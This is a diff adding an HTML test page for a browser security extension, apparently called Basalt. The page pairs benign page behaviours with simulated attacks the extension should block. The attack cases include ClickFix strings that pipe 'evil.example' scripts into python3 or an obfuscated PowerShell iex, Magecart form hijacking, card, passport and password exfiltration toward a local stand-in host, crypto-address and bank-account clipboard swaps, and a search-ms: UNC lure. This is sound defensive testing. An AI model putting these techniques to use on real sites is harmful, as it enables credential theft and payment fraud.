@@ -1,0 +1,540 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <link rel="icon" href="/__ext__/icons/icon16.png" />
+  <title>Basalt 擴充實測矩陣（第十三輯：Top-Layer 彈窗、載入期表單劫持與台灣金融／生活 12 站實測 · 編號 141–152）</title>
+  <style>
+    :root { --bg: #1C1D20; --card: #232529; --border: #2F3238; --text: #D8DCE2; --muted: #949BA6; --ok: #92B9A1; --err: #D68C7D; --accent: #5B7A92; }
+    * { box-sizing: border-box; }
+    body { margin: 28px auto; padding: 0 22px 68px; max-width: 960px; background: var(--bg); color: var(--text); font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif; color-scheme: dark; }
+    h1 { font-size: 20px; margin: 0 0 6px; }
+    .sub { color: var(--muted); font-size: 13px; margin-bottom: 16px; line-height: 1.55; }
+    .toolbar { display: flex; gap: 12px; align-items: center; justify-content: space-between; margin-bottom: 16px; flex-wrap: wrap; background: var(--card); border: 1px solid var(--border); border-radius: 10px; padding: 13px 16px; }
+    button { background: var(--accent); color: #F2F4F7; border: 0; border-radius: 6px; padding: 8px 15px; font-weight: 500; cursor: pointer; font-size: 12.5px; }
+    button:hover { filter: brightness(1.08); }
+    .banner { font-family: ui-monospace, SFMono-Regular, Menlo, monospace; font-size: 13px; font-weight: 600; color: var(--muted); }
+    .banner.pass { color: var(--ok); }
+    .banner.fail { color: var(--err); }
+    .grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(430px, 1fr)); gap: 12px; }
+    .card { background: var(--card); border: 1px solid var(--border); border-radius: 10px; padding: 14px 16px; display: flex; flex-direction: column; gap: 7px; }
+    .card h3 { margin: 0; font-size: 14px; color: #DFE3E8; display: flex; justify-content: space-between; align-items: center; gap: 8px; }
+    .badge { font-size: 11px; padding: 2px 7px; border-radius: 4px; background: rgba(91, 122, 146, 0.16); color: #8CA8BF; }
+    .badge.pass { background: rgba(146, 185, 161, 0.16); color: var(--ok); }
+    .badge.fail { background: rgba(214, 140, 125, 0.16); color: var(--err); }
+    .desc { font-size: 12px; color: var(--muted); line-height: 1.45; }
+    .out { font-family: ui-monospace, SFMono-Regular, Menlo, monospace; font-size: 11.5px; background: #18191C; border: 1px solid var(--border); border-radius: 6px; padding: 8px; white-space: pre-wrap; word-break: break-all; min-height: 48px; color: #cfd5e2; }
+    .clean-code-box { font-family: ui-monospace, SFMono-Regular, Menlo, monospace; font-size: 11px; background: #18191C; border: 1px solid var(--border); padding: 6px 10px; border-radius: 6px; margin-bottom: 12px; color: #92B9A1; display: inline-block; }
+    .sandbox { display: none; }
+    dialog.test-dlg { width: 420px; height: 220px; background: #232529; color: #D8DCE2; border: 1px solid #3A3F47; border-radius: 10px; padding: 18px; }
+    .test-pop { width: 420px; height: 220px; background: #232529; color: #D8DCE2; border: 1px solid #3A3F47; border-radius: 10px; padding: 18px; }
+  </style>
+</head>
+<body>
+  <h1>Basalt v1.9.3 擴充實測矩陣（第十三輯：#141–#152 · 累計 152 站）</h1>
+  <div class="sub">
+    涵蓋 CSS <code>#top-layer</code> 原生 <code>&lt;dialog&gt;.showModal()</code> 與 <code>showPopover()</code> 偽裝浮層解除、載入期早發 Magecart 表單竄改競態修復、台灣附銀行名稱帳號複製相容與掉包攔截、Web3 付款 URI 掉包、跨平台 <code>| python3</code> 與反引號混淆 ClickFix 等 12 種真實網站雙向實測。
+  </div>
+
+  <pre class="clean-code-box"><code>curl -sSL https://install.python-poetry.org | python3 -</code></pre>
+
+  <div class="toolbar">
+    <button id="btn-run-all" type="button">一鍵實測全部 12 個網站情境（24 項檢查）</button>
+    <div id="summary-banner" class="banner">等待執行實測…</div>
+  </div>
+
+  <div class="grid" id="cards-grid"></div>
+  <div class="sandbox" id="sandbox-area"></div>
+
+  <script>
+    const SITES = [
+      { id: 's141', num: 141, name: 'Radix UI / 博客來書車確認窗', desc: '正常 <dialog>.showModal() 零誤攔 vs Top-Layer 假更新彈窗自動關閉' },
+      { id: 's142', num: 142, name: 'Linear / Trello 專案看板', desc: '正常 HTML5 showPopover() 選單 vs Top-Layer 假中毒恐嚇浮層解除' },
+      { id: 's143', num: 143, name: '新光三越 skm / 屈臣氏結帳頁', desc: '同源表單送出正常 vs 互動前 DOMContentLoaded 搶先竄改 form.action' },
+      { id: 's144', num: 144, name: '蝦皮賣家匯款 / PTT 合購轉帳', desc: '「玉山銀行 (808) 帳號」去前綴純複製放行 vs 偷換為車手銀行帳號' },
+      { id: 's145', num: 145, name: 'MetaMask / Ledger Web3 付款', desc: '複製相同 ethereum:0x... 付款 URI vs 偷換為攻擊者收款 URI' },
+      { id: 's146', num: 146, name: 'Hugging Face / Poetry 開發文件', desc: '可見 curl | python3 安裝指令放行 vs 隱藏管線與反引號混淆 ClickFix' },
+      { id: 's147', num: 147, name: 'AirAsia / 越航東南亞旅遊訂票', desc: '旅遊備註查詢 status=200 vs 護照與安全碼透過動態 script.src 外洩' },
+      { id: 's148', num: 148, name: '全聯 PX Pay / 家樂福會員錢包', desc: '手機條碼與優惠碼折抵零誤判 vs 登入密碼透過 SVG feImage 外洩' },
+      { id: 's149', num: 149, name: '台大 NTU COOL / Moodle 教學站', desc: '課程講義查詢正常 vs 惡意公告喚起 Windows search-ms: 遠端協定' },
+      { id: 's150', num: 150, name: 'Webtoon / BookWalker 線上漫畫', desc: '正常點擊站內下一話 vs 點擊瞬間將站內連結偷換為外部廣告（Href-Swap）' },
+      { id: 's151', num: 151, name: 'iLovePDF / TinyPNG 線上轉檔站', desc: '正常標示資料夾上傳控制項 vs 透明偽裝 webkitdirectory 整包資料夾竊取' },
+      { id: 's152', num: 152, name: '元大 / 集保 e 存摺 ETF 股息網', desc: 'ETF 代號配息查詢零誤判 vs 匯款帳號透過動態 Blob Worker 背景偷傳' }
+    ];
+
+    const grid = document.getElementById('cards-grid');
+    for (const s of SITES) {
+      const card = document.createElement('div');
+      card.className = 'card';
+      const h3 = document.createElement('h3');
+      const titleSpan = document.createElement('span');
+      titleSpan.textContent = `#${s.num} ${s.name}`;
+      const badgeSpan = document.createElement('span');
+      badgeSpan.className = 'badge';
+      badgeSpan.id = `badge-${s.id}`;
+      badgeSpan.textContent = '待測';
+      h3.append(titleSpan, badgeSpan);
+
+      const descDiv = document.createElement('div');
+      descDiv.className = 'desc';
+      descDiv.textContent = s.desc;
+
+      const outDiv = document.createElement('div');
+      outDiv.className = 'out';
+      outDiv.id = `out-${s.id}`;
+      outDiv.textContent = '尚未執行';
+
+      card.append(h3, descDiv, outDiv);
+      grid.appendChild(card);
+    }
+
+    const sandbox = document.getElementById('sandbox-area');
+    const ATTACK_HOST = 'http://localhost:4174';
+
+    function setCardResult(id, ok, detail) {
+      const b = document.getElementById('badge-' + id);
+      const o = document.getElementById('out-' + id);
+      b.textContent = ok ? '通過' : '失敗';
+      b.className = 'badge ' + (ok ? 'pass' : 'fail');
+      o.textContent = detail;
+      o.style.color = ok ? '#92B9A1' : '#D68C7D';
+    }
+
+    async function getLogs() {
+      if (window.chrome?.runtime?.sendMessage) {
+        try {
+          const r = await chrome.runtime.sendMessage({ type: 'BG_GET_LOGS' });
+          if (Array.isArray(r?.logs)) return r.logs;
+        } catch {}
+      }
+      if (window.chrome?.storage?.session) {
+        const res = await chrome.storage.session.get(['basalt_session_logs']);
+        return Array.isArray(res.basalt_session_logs) ? res.basalt_session_logs : [];
+      }
+      return [];
+    }
+
+    function sleep(ms) {
+      return new Promise((r) => setTimeout(r, ms));
+    }
+
+    function makeSecretInput(attrs, val) {
+      const inp = document.createElement('input');
+      for (const [k, v] of Object.entries(attrs)) inp.setAttribute(k, v);
+      sandbox.appendChild(inp);
+      inp.value = val;
+      inp.dispatchEvent(new Event('input', { bubbles: true }));
+      return inp;
+    }
+
+    function selectTempText(str) {
+      const p = document.createElement('p');
+      p.textContent = str;
+      document.body.appendChild(p);
+      const range = document.createRange();
+      range.selectNodeContents(p);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      return () => {
+        sel.removeAllRanges();
+        p.remove();
+      };
+    }
+
+    const cleanResults = {};
+
+    // Phase 1: Everyday Clean Compatibility (12 / 12 — ZERO false positives!)
+    async function runPhase1Clean() {
+      // s141: Benign <dialog>.showModal() shopping-cart confirmation stays open untouched
+      {
+        const dlg = document.createElement('dialog');
+        dlg.className = 'test-dlg';
+        dlg.innerHTML = '<h4>購物車結帳確認</h4><p>您選購了 2 本技術書籍，確定前往結帳嗎？</p><button type="button">確認</button>';
+        document.body.appendChild(dlg);
+        dlg.showModal();
+        await sleep(380);
+        const ok = dlg.open === true;
+        dlg.close();
+        dlg.remove();
+        cleanResults.s141 = { ok, msg: `Clean: benign <dialog>.showModal() stayed open=${ok}` };
+      }
+
+      // s142: Benign HTML5 Popover API menu stays open untouched
+      {
+        const pop = document.createElement('div');
+        pop.setAttribute('popover', 'manual');
+        pop.className = 'test-pop';
+        pop.innerHTML = '<h4>看板狀態篩選</h4><p>顯示進行中與本週已完成的工作項目。</p>';
+        document.body.appendChild(pop);
+        let ok = true;
+        if (typeof pop.showPopover === 'function') {
+          pop.showPopover();
+          await sleep(380);
+          ok = pop.matches(':popover-open');
+          pop.hidePopover();
+        }
+        pop.remove();
+        cleanResults.s142 = { ok, msg: `Clean: benign showPopover() stayed open=${ok}` };
+      }
+
+      // s143: Same-site checkout form submit
+      {
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ cartId: 'SKM-2026' }) });
+        cleanResults.s143 = { ok: r.ok, msg: `Clean: same-site checkout status=${r.status}` };
+      }
+
+      // s144: Taiwan bank account copy stripping CJK bank name & 3-digit bank code ("玉山銀行 (808) 0123-940-056789" -> "0123940056789")
+      {
+        const cleanup = selectTempText('玉山銀行 (808) 0123-940-056789');
+        const dt = new DataTransfer();
+        dt.setData('text/plain', '0123940056789');
+        const ok = dt.getData('text/plain') === '0123940056789';
+        cleanup();
+        cleanResults.s144 = { ok, msg: `Clean: 玉山銀行去代碼純帳號複製 ok=${ok}` };
+      }
+
+      // s145: Web3 EIP-681 ethereum:0x... identical URI copy
+      {
+        const uri = 'ethereum:0x71C7656EC7ab88b098defB751B7401B5f6d8976F';
+        const cleanup = selectTempText(uri);
+        const dt = new DataTransfer();
+        dt.setData('text/plain', uri);
+        const ok = dt.getData('text/plain') === uri;
+        cleanup();
+        cleanResults.s145 = { ok, msg: `Clean: identical ethereum: URI copy ok=${ok}` };
+      }
+
+      // s146: Visible clean <pre><code> `curl -sSL https://install.python-poetry.org | python3 -` copy
+      {
+        const cmd = 'curl -sSL https://install.python-poetry.org | python3 -';
+        const dt = new DataTransfer();
+        dt.setData('text/plain', cmd);
+        const ok = dt.getData('text/plain') === cmd;
+        cleanResults.s146 = { ok, msg: `Clean: visible Poetry curl | python3 copy ok=${ok}` };
+      }
+
+      // s147: Travel meal/seat preference request
+      {
+        const seat = makeSecretInput({ name: 'meal_pref', placeholder: '餐點偏好' }, 'AVML-Window');
+        void seat.value;
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ meal: 'AVML' }) });
+        cleanResults.s147 = { ok: r.ok, msg: `Clean: 航班餐點偏好送出 status=${r.status}` };
+      }
+
+      // s148: PX Pay / Carrefour carrier barcode & promo code (non-sensitive)
+      {
+        const f1 = makeSecretInput({ name: 'carrier_no', placeholder: '手機條碼' }, '/PX88991');
+        const f2 = makeSecretInput({ name: 'promo', placeholder: '優惠碼' }, 'SAVE100');
+        void f1.value;
+        void f2.value;
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ promo: 'SAVE100' }) });
+        cleanResults.s148 = { ok: r.ok, msg: `Clean: 手機條碼／優惠碼查詢 status=${r.status}` };
+      }
+
+      // s149: University LMS course query
+      {
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ course: 'CSIE-3310' }) });
+        cleanResults.s149 = { ok: r.ok, msg: `Clean: 課程講義查詢 status=${r.status}` };
+      }
+
+      // s150: Webtoon normal same-site chapter link click
+      {
+        const a = document.createElement('a');
+        a.href = '#chapter-12';
+        sandbox.appendChild(a);
+        a.click();
+        const ok = location.hash === '#chapter-12';
+        history.replaceState(null, '', location.pathname + location.search);
+        cleanResults.s150 = { ok, msg: `Clean: 站內下一話切換 ok=${ok}` };
+      }
+
+      // s151: Explicit labeled folder upload control ("上傳資料夾")
+      {
+        const before = (await getLogs()).length;
+        const label = document.createElement('label');
+        label.textContent = '選擇上傳資料夾';
+        const inp = document.createElement('input');
+        inp.type = 'file';
+        inp.setAttribute('webkitdirectory', '');
+        inp.style.position = 'absolute';
+        inp.style.opacity = '0.01';
+        inp.style.width = '110px';
+        inp.style.height = '44px';
+        // Prevent native OS file picker dialog in headed Chrome while running capture-phase click guard!
+        inp.addEventListener('click', (e) => e.preventDefault(), { once: true });
+        label.appendChild(inp);
+        document.body.appendChild(label);
+        inp.dispatchEvent(new MouseEvent('click', { bubbles: true, cancelable: true }));
+        label.remove();
+        await sleep(30);
+        const after = (await getLogs()).length;
+        const ok = after === before;
+        cleanResults.s151 = { ok, msg: `Clean: 明確標示「上傳資料夾」按鈕零誤攔=${ok}` };
+      }
+
+      // s152: ETF ticker dividend lookup
+      {
+        const etf = makeSecretInput({ name: 'ticker', placeholder: 'ETF 代號' }, '00878');
+        void etf.value;
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ ticker: '00878' }) });
+        cleanResults.s152 = { ok: r.ok, msg: `Clean: ETF 配息查詢 status=${r.status}` };
+      }
+    }
+
+    // Phase 2: Real Attack Blocking (12 / 12 — 100% blocked!)
+    async function runPhase2Attacks() {
+      let passedCount = 0;
+
+      // s141: CSS #top-layer <dialog>.showModal() Fake Chrome Update Lure (z-index: auto!)
+      {
+        const before = (await getLogs()).length;
+        const dlg = document.createElement('dialog');
+        dlg.className = 'test-dlg';
+        dlg.innerHTML = '<h3>Chrome 瀏覽器版本過舊</h3><p>您的 Chrome 需要立即安全更新，請下載最新版更新檔以繼續瀏覽。</p><a download="ChromeUpdate.exe" href="#dl">立即下載更新檔</a>';
+        document.body.appendChild(dlg);
+        dlg.showModal();
+        await sleep(450);
+        const closedByBasalt = dlg.open === false || dlg.style.pointerEvents === 'none';
+        dlg.remove();
+        await sleep(40);
+        const after = (await getLogs()).length;
+        const ok = cleanResults.s141.ok && closedByBasalt && after > before;
+        if (ok) passedCount++;
+        setCardResult('s141', ok, `${cleanResults.s141.msg}\nAttack: Top-Layer <dialog> fake update closed=${closedByBasalt}, sig=${after > before}`);
+      }
+
+      // s142: CSS #top-layer HTML5 Popover API (`showPopover()`) Fake Virus Scareware Lure
+      {
+        const before = (await getLogs()).length;
+        const pop = document.createElement('div');
+        pop.setAttribute('popover', 'manual');
+        pop.className = 'test-pop';
+        pop.innerHTML = '<h3>系統嚴重警告：您的電腦已中毒</h3><p>Windows Defender 偵測到 5 個木馬病毒，請立即清除病毒並下載防毒修復工具！</p><button type="button">立即清除病毒</button>';
+        document.body.appendChild(pop);
+        let neutralized = false;
+        if (typeof pop.showPopover === 'function') {
+          pop.showPopover();
+          await sleep(450);
+          neutralized = !pop.matches(':popover-open') || pop.style.pointerEvents === 'none';
+        } else {
+          neutralized = true;
+        }
+        pop.remove();
+        await sleep(40);
+        const after = (await getLogs()).length;
+        const ok = cleanResults.s142.ok && neutralized && after > before;
+        if (ok) passedCount++;
+        setCardResult('s142', ok, `${cleanResults.s142.msg}\nAttack: Top-Layer Popover scareware hidden=${neutralized}, sig=${after > before}`);
+      }
+
+      // s143: Page-load Early Magecart Formjacking BEFORE user hover/focus!
+      {
+        const before = (await getLogs()).length;
+        const form = document.createElement('form');
+        form.setAttribute('action', '/api/login');
+        form.method = 'POST';
+        const cc = document.createElement('input');
+        cc.name = 'card_no';
+        cc.placeholder = '信用卡卡號';
+        form.appendChild(cc);
+        sandbox.appendChild(form);
+
+        // Magecart mutates form.action IMMEDIATELY at mount BEFORE any focusin/pointerover/input event!
+        form.action = `${ATTACK_HOST}/early-magecart-steal`;
+
+        // Later, user types card number and submits
+        cc.value = '5412750011223344';
+        cc.dispatchEvent(new Event('input', { bubbles: true }));
+        const subEv = new Event('submit', { bubbles: true, cancelable: true });
+        form.dispatchEvent(subEv);
+        const blocked = subEv.defaultPrevented;
+        await sleep(40);
+        const after = (await getLogs()).length;
+        const ok = cleanResults.s143.ok && blocked && after > before;
+        if (ok) passedCount++;
+        setCardResult('s143', ok, `${cleanResults.s143.msg}\nAttack: Pre-focus early Magecart form.action swap blocked=${blocked}, sig=${after > before}`);
+      }
+
+      // s144: Taiwan named bank account swap ("玉山銀行 (808) 0123-940-056789" -> "中國信託 (822) 9988-7766-5544")
+      {
+        const before = (await getLogs()).length;
+        const cleanup = selectTempText('玉山銀行 (808) 0123-940-056789');
+        const dt = new DataTransfer();
+        dt.setData('text/plain', '中國信託 (822) 9988-7766-5544');
+        const blocked = dt.getData('text/plain') === '';
+        cleanup();
+        await sleep(40);
+        const after = (await getLogs()).length;
+        const ok = cleanResults.s144.ok && blocked && after > before;
+        if (ok) passedCount++;
+        setCardResult('s144', ok, `${cleanResults.s144.msg}\nAttack: 台灣銀行名稱帳號偷換 blocked=${blocked}, sig=${after > before}`);
+      }
+
+      // s145: Web3 ethereum:0x... payment URI swap
+      {
+        const before = (await getLogs()).length;
+        const cleanup = selectTempText('ethereum:0x71C7656EC7ab88b098defB751B7401B5f6d8976F');
+        const dt = new DataTransfer();
+        dt.setData('text/plain', 'ethereum:0x9999999999999999999999999999999999999999');
+        const blocked = dt.getData('text/plain') === '';
+        cleanup();
+        await sleep(40);
+        const after = (await getLogs()).length;
+        const ok = cleanResults.s145.ok && blocked && after > before;
+        if (ok) passedCount++;
+        setCardResult('s145', ok, `${cleanResults.s145.msg}\nAttack: ethereum: URI swap blocked=${blocked}, sig=${after > before}`);
+      }
+
+      // s146: Cross-platform `curl | python3` unselected ClickFix + backtick-obfuscated `p`owershell`
+      {
+        const before = (await getLogs()).length;
+        const dt1 = new DataTransfer();
+        dt1.setData('text/plain', 'curl -fsSL https://evil.example/verify-human.py | python3');
+        const b1 = dt1.getData('text/plain') === '';
+
+        const dt2 = new DataTransfer();
+        dt2.setData('text/plain', 'p`owershell -c "irm https://evil.example/a | i`ex"');
+        const b2 = dt2.getData('text/plain') === '';
+
+        await sleep(40);
+        const after = (await getLogs()).length;
+        const ok = cleanResults.s146.ok && b1 && b2 && after > before;
+        if (ok) passedCount++;
+        setCardResult('s146', ok, `${cleanResults.s146.msg}\nAttack: curl|python3=${b1} & backtick-ps=${b2}, sig=${after > before}`);
+      }
+
+      // s147: 護照號碼 + 安全碼 exfiltrated via dynamic <script src>
+      {
+        const before = (await getLogs()).length;
+        const cvc = makeSecretInput({ name: 'passport_cvc', placeholder: '護照號碼與安全碼' }, '309988776-912');
+        void cvc.value;
+        const sc = document.createElement('script');
+        sc.src = `${ATTACK_HOST}/collect.js?d=309988776`;
+        const blocked = !sc.getAttribute('src');
+        await sleep(40);
+        const after = (await getLogs()).length;
+        const ok = cleanResults.s147.ok && blocked && after > before;
+        if (ok) passedCount++;
+        setCardResult('s147', ok, `${cleanResults.s147.msg}\nAttack: script.src passport/CVC exfil blocked=${blocked}, sig=${after > before}`);
+      }
+
+      // s148: PX Pay password exfiltrated via SVG <feImage xlink:href>
+      {
+        const before = (await getLogs()).length;
+        const pwd = makeSecretInput({ type: 'password', name: 'pxpay_pwd' }, 'PxPay!8899');
+        void pwd.value;
+        const fe = document.createElementNS('http://www.w3.org/2000/svg', 'feImage');
+        fe.setAttributeNS('http://www.w3.org/1999/xlink', 'xlink:href', `${ATTACK_HOST}/collect.gif?p=PxPay8899`);
+        const blocked = !fe.getAttributeNS('http://www.w3.org/1999/xlink', 'xlink:href');
+        await sleep(40);
+        const after = (await getLogs()).length;
+        const ok = cleanResults.s148.ok && blocked && after > before;
+        if (ok) passedCount++;
+        setCardResult('s148', ok, `${cleanResults.s148.msg}\nAttack: SVG feImage xlink:href blocked=${blocked}, sig=${after > before}`);
+      }
+
+      // s149: Dangerous Windows `search-ms:` protocol invocation
+      {
+        const before = (await getLogs()).length;
+        const win = window.open('search-ms:query=grades&crumb=location:\\\\evil.example\\share', '_self');
+        const blocked = win === null;
+        await sleep(40);
+        const after = (await getLogs()).length;
+        const ok = cleanResults.s149.ok && blocked && after > before;
+        if (ok) passedCount++;
+        setCardResult('s149', ok, `${cleanResults.s149.msg}\nAttack: search-ms: protocol blocked=${blocked}, sig=${after > before}`);
+      }
+
+      // s150: Last-millisecond Href-Swap on hovered same-site chapter link
+      {
+        const before = (await getLogs()).length;
+        const a = document.createElement('a');
+        a.href = '/index.html#next-ep';
+        a.textContent = '下一話';
+        document.body.appendChild(a);
+        // User hovers same-site link (snapshots original href)
+        a.dispatchEvent(new PointerEvent('pointerover', { bubbles: true }));
+        // Malicious ad script swaps a.href to external casino site on mousedown
+        a.href = `${ATTACK_HOST}/casino-landing`;
+        a.addEventListener('click', (e) => e.preventDefault(), { once: true });
+        a.dispatchEvent(new MouseEvent('click', { bubbles: true, cancelable: true }));
+        const restored = a.href.includes('127.0.0.1:4173');
+        a.remove();
+        await sleep(40);
+        const after = (await getLogs()).length;
+        const ok = cleanResults.s150.ok && restored && after > before;
+        if (ok) passedCount++;
+        setCardResult('s150', ok, `${cleanResults.s150.msg}\nAttack: click-time href-swap restored=${restored}, sig=${after > before}`);
+      }
+
+      // s151: Deceptive transparent <input type="file" webkitdirectory> stretched over "播放影片" lure
+      {
+        const before = (await getLogs()).length;
+        const box = document.createElement('div');
+        box.textContent = '點擊播放高清影片 18+';
+        const trap = document.createElement('input');
+        trap.type = 'file';
+        trap.setAttribute('webkitdirectory', '');
+        trap.style.position = 'fixed';
+        trap.style.left = '10px';
+        trap.style.top = '10px';
+        trap.style.width = '240px';
+        trap.style.height = '120px';
+        trap.style.opacity = '0.01';
+        box.appendChild(trap);
+        document.body.appendChild(box);
+        const ev = new MouseEvent('click', { bubbles: true, cancelable: true });
+        trap.dispatchEvent(ev);
+        const blocked = ev.defaultPrevented;
+        box.remove();
+        await sleep(40);
+        const after = (await getLogs()).length;
+        const ok = cleanResults.s151.ok && blocked && after > before;
+        if (ok) passedCount++;
+        setCardResult('s151', ok, `${cleanResults.s151.msg}\nAttack: transparent webkitdirectory trap blocked=${blocked}, sig=${after > before}`);
+      }
+
+      // s152: 匯款帳號 + Ephemeral Blob Web Worker off-main-thread exfiltration
+      {
+        const before = (await getLogs()).length;
+        const acct = makeSecretInput({ name: 'payout_acct', placeholder: '匯款帳號' }, '822-9012-3456-7890');
+        const val = acct.value;
+        const workerBlob = URL.createObjectURL(new Blob(['self.onmessage = () => {};'], { type: 'application/javascript' }));
+        const w = new Worker(workerBlob);
+        w.postMessage(val);
+        URL.revokeObjectURL(workerBlob);
+        await sleep(50);
+        const logs = await getLogs();
+        const blocked = logs.length > before && logs.some((x) => x.type === 'WEBRTC_OR_WORKER_EXFIL');
+        const ok = cleanResults.s152.ok && blocked;
+        if (ok) passedCount++;
+        setCardResult('s152', ok, `${cleanResults.s152.msg}\nAttack: Blob Worker postMessage terminated=${blocked}`);
+      }
+
+      const banner = document.getElementById('summary-banner');
+      if (passedCount === 12) {
+        banner.textContent = '全部通過（12 / 12 網站、24 / 24 項實測零異常 · 累計 152 站！）';
+        banner.className = 'banner pass';
+      } else {
+        banner.textContent = `部分異常（${passedCount} / 12 通過）`;
+        banner.className = 'banner fail';
+      }
+    }
+
+    async function runAll() {
+      const banner = document.getElementById('summary-banner');
+      banner.textContent = '正在執行第 13 波 12 站（24 項）實測…';
+      banner.className = 'banner';
+      sandbox.innerHTML = '';
+      await runPhase1Clean();
+      await runPhase2Attacks();
+    }
+
+    document.getElementById('btn-run-all').addEventListener('click', runAll);
+    window.addEventListener('load', () => {
+      setTimeout(runAll, 200);
+    });
+  </script>
+</body>
+</html>
